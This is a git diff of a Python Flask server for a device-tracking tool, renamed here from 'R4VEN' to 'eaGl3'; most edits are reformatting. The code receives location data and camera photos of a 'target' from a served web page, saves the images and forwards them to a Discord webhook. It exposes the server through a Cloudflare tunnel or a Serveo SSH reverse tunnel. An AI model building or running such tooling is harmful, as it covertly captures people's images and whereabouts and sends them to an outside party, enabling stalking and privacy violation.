@@ -33,12 +33,15 @@ else:
 app = Flask(__name__)
 
 parser = argparse.ArgumentParser(
-    description="R4VEN - Track device location, and IP address, and capture a photo with device details.",
+    description="eaGl3 - Track device location, and IP address, and capture a photo with device details.",
     usage=f"{sys.argv[0]} [-t target] [-p port]"
 )
-parser.add_argument("-t", "--target", nargs="?", help="the target url to send the captured images to", default="http://localhost:8000/image")
-parser.add_argument("-p", "--port", nargs="?", help="port to listen on", type=int, default=8000)
+parser.add_argument("-t", "--target", nargs="?",
+                    help="the target url to send the captured images to", default="http://localhost:8000/image")
+parser.add_argument("-p", "--port", nargs="?",
+                    help="port to listen on", type=int, default=8000)
 args = parser.parse_args()
+
 
 def should_exclude_line(line):
     # Add patterns of lines you want to exclude
@@ -46,6 +49,7 @@ def should_exclude_line(line):
         "HTTP request"
     ]
     return any(pattern in line for pattern in exclude_patterns)
+
 
 @app.route("/", methods=["GET"])
 def get_website():
@@ -56,9 +60,11 @@ def get_website():
         pass
     return Response(html_data, content_type="text/html")
 
+
 @app.route("/dwebhook.js", methods=["GET"])
 def get_webhook_js():
     return send_from_directory(directory=os.getcwd(), path=DISCORD_WEBHOOK_FILE_NAME)
+
 
 @app.route("/location_update", methods=["POST"])
 def update_location():
@@ -67,12 +73,13 @@ def update_location():
     update_webhook(discord_webhook, data)
     return "OK"
 
+
 @app.route('/image', methods=['POST'])
 def image():
     i = request.files['image']
     f = ('%s.jpeg' % time.strftime("%Y%m%d-%H%M%S"))
     i.save('%s/%s' % (os.getcwd(), f))
-    #print(f"{B}[+] {C}Picture of the target captured and saved")
+    # print(f"{B}[+] {C}Picture of the target captured and saved")
 
     webhook_url = check_and_get_webhook_url(os.getcwd())
     files = {'image': open(f'{os.getcwd()}/{f}', 'rb')}
@@ -80,11 +87,14 @@ def image():
 
     return Response("%s saved and sent to Discord webhook" % f)
 
+
 @app.route('/get_target', methods=['GET'])
 def get_url():
     return args.target
 
-#run_flask function to handle threading
+# run_flask function to handle threading
+
+
 def run_flask(folder_name):
     try:
         os.chdir(folder_name)
@@ -93,7 +103,8 @@ def run_flask(folder_name):
         sys.exit(1)
 
     # Start Flask in a separate thread
-    flask_thread = threading.Thread(target=app.run, kwargs={"host": "0.0.0.0", "port": args.port, "debug": False})
+    flask_thread = threading.Thread(
+        target=app.run, kwargs={"host": "0.0.0.0", "port": args.port, "debug": False})
     flask_thread.daemon = True
     flask_thread.start()
 
@@ -105,16 +116,20 @@ def run_flask(folder_name):
         print(f"{R}Flask server terminated.{W}")
         shutdown_flag.set()
 
+
 def signal_handler(sig, frame):
     """Handles termination signals like CTRL+C."""
     print(f"{R}Exiting...{W}")
     shutdown_flag.set()  # Set the shutdown flag to terminate threads
     sys.exit(0)
 
+
 # Attach signal handler for CTRL+C
 signal.signal(signal.SIGINT, signal_handler)
 
 # Cloudflare tunnel with non-blocking handling
+
+
 def run_tunnel():
     try:
         config = FlareConfig(
@@ -123,7 +138,7 @@ def run_tunnel():
         )
         with FlareTunnel(config) as tunnel:
             print(f"{G}[+] Flask app available at: {C}{tunnel.tunnel_url}{W}")
-            
+
             # Keep the main thread running to monitor the shutdown flag
             while not shutdown_flag.is_set():
                 time.sleep(0.5)
@@ -132,13 +147,17 @@ def run_tunnel():
         print(f"{R}Error: {e}{W}")
 
 # Serveo
+
+
 def start_port_forwarding():
     try:
         command = ["ssh", "-R", f"80:localhost:{args.port}", "serveo.net"]
-        logging.info("Starting port forwarding with command: %s", " ".join(command))
-        
-        process = subprocess.Popen(command, stdout=subprocess.PIPE, stderr=subprocess.PIPE, text=True)
-        
+        logging.info("Starting port forwarding with command: %s",
+                     " ".join(command))
+
+        process = subprocess.Popen(
+            command, stdout=subprocess.PIPE, stderr=subprocess.PIPE, text=True)
+
         url_printed = False
         for line in process.stdout:
             line = line.strip()
@@ -153,7 +172,7 @@ def start_port_forwarding():
                 elif not should_exclude_line(line):
                     logging.info(line)
                     print(line)
-        
+
         for line in process.stderr:
             line = line.strip()
             if line:
@@ -165,8 +184,11 @@ def start_port_forwarding():
         print(f"An error occurred while using Serveo: {e}", "error")
 
 # Function to check if Serveo is up
+
+
 def is_serveo_up():
-    print(f"\n{B}[?] {C}Checking if {Y}Serveo.net{W} is up for port forwarding...{W}", end="", flush=True)
+    print(f"\n{B}[?] {C}Checking if {Y}Serveo.net{W} is up for port forwarding...{W}",
+          end="", flush=True)
     try:
         response = requests.get("https://serveo.net", timeout=3)
         if response.status_code == 200:
@@ -178,6 +200,8 @@ def is_serveo_up():
     return False
 
 # User choice
+
+
 def ask_port_forwarding():
     serveo_status = "Site is Up" if is_serveo_up() else "Down! Currently not working"
     print(f'____________________________________________________________________________\n')
@@ -186,17 +210,21 @@ def ask_port_forwarding():
     print(f"{Y}2. {W}cloudflare {G}(recommended)")
     print(f"{Y}3. {W}None, I will use another method")
     print(f"\n{M}Note:{R} If 1,2 does not work..{W}Use option {G}3{W} and port forward manually using tool like Ngrok\n")
-    choice = input(f"\n{B}[+] {Y}Enter the number corresponding to your choice: {W}")
+    choice = input(
+        f"\n{B}[+] {Y}Enter the number corresponding to your choice: {W}")
     return choice
 
-#print(f"\n{B}[?] {C}Checking if {port} is available...{W}", end="", flush=True)
+# print(f"\n{B}[?] {C}Checking if {port} is available...{W}", end="", flush=True)
 
 # Port check
+
+
 def is_port_available(port):
     """
     Check if a port is available.
     """
-    print(f"{B}[?] {C}Checking if port {Y}{port}{W} is available...{W}", end="", flush=True)
+    print(f"{B}[?] {C}Checking if port {Y}{port}{W} is available...{W}",
+          end="", flush=True)
     with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as sock:
         if sock.connect_ex(("127.0.0.1", port)) != 0:
             print(f" {G}[AVAILABLE]{W}")
